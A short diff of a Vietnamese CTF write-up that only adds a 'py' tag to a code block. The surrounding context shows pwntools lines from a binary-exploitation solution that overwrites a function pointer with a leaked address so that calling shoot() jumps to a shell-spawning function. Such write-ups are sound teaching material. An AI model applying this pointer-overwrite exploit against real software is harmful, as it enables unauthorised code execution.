@@ -353,7 +353,7 @@ p.sendafter(b'Enter new inscription > ', b'A'*0x50)
 - Giờ em chỉ cần lấy địa chỉ binary ban đầu leak được cộng thêm 8 và ghi đè vào active_gun(), lúc ghi description mới thì em cũng sẽ đặt địa chỉ Meow_power() ở đầu để khi gọi shoot() thì sẽ nhảy vào và tạo shell
 
 ### Overwrite active_weapon
-```
+```py
 start_descripton = binary_leak + 8
 p.sendlineafter(b'> ', b'4')
 p.sendafter(b'Enter new inscription > ', p64(exe.sym['Meow_power']) + b'A'*0x48 + p64(start_descripton))
